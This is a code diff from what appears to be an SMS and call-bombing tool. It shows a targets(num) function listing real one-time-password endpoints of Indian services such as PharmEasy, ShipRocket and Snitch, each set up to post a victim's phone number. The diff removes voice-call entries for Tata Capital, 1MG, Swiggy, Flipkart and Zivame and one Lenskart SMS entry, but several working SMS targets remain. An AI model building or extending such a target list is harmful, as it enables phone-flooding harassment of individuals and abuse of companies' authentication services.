@@ -20,15 +20,6 @@ function targets(num) {
   const a = (name, type, url, method, headers, body) => ({ name, type, url, method, headers, body });
 
   return [
-    // === CALL APIs ===
-a("Tata Capital Voice Call","Call","https://mobapp.tatacapital.com/DLPDelegator/authentication/mobile/v0.1/sendOtpOnVoice","POST",{"Content-Type":"application/json"},J({"phone":n,"isOtpViaCallAtLogin":"true"})),
-a("1MG Voice Call","Call","https://www.1mg.com/auth_api/v6/create_token","POST",{"Content-Type":"application/json"},J({"number":n,"otp_on_call":true})),
-a("Swiggy Call Verification","Call","https://profile.swiggy.com/api/v3/app/request_call_verification","POST",{"Content-Type":"application/json"},J({"mobile":n})),
-a("Flipkart Voice Call","Call","https://www.flipkart.com/api/6/user/voice-otp/generate","POST",{"Content-Type":"application/json"},J({"mobile":n})),
-a("Zivame Voice Call","Call","https://api.zivame.com/v2/customer/login/send-otp","POST",{"Content-Type":"application/json"},J({"phone_number":n,"otp_type":"voice"})),
-
-// === SMS APIs ===
-a("Lenskart SMS","SMS","https://api-gateway.juno.lenskart.com/v3/customers/sendOtp","POST",{"Content-Type":"application/json"},J({"phoneCode":"+91","telephone":n})),
 a("PharmEasy SMS","SMS","https://pharmeasy.in/api/v2/auth/send-otp","POST",{"Content-Type":"application/json"},J({"phone":n})),
 a("Snitch SMS","SMS","https://mxemjhp3rt.ap-south-1.awsapprunner.com/auth/otps/v2","POST",{"Content-Type":"application/json"},J({"mobile_number":`+91${n}`})),
 a("ShipRocket SMS","SMS","https://sr-wave-api.shiprocket.in/v1/customer/auth/otp/send","POST",{"Content-Type":"application/json"},J({"mobileNumber":n})),
